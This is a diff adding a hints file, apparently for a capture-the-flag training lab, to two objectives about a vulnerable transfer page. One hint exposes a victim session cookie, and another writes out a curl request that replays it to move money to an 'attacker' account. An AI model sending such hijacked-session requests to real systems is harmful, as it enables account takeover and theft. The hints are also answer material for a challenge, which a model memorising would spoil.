@@ -1,0 +1,12 @@
+- objectiveId: obj-bank
+  hints:
+    - "curl http://10.10.20.17/"
+    - "The transfer page shows the victim session cookie in debug info: victim-abc123."
+  cost: 3
+
+- objectiveId: obj-csrf
+  hints:
+    - "The POST /transfer handler checks only the session cookie."
+    - "Send the victim cookie with the request:"
+    - "curl -X POST -b \"session=victim-abc123\" -d \"to=attacker&amount=1000\" http://10.10.20.17/transfer"
+  cost: 5
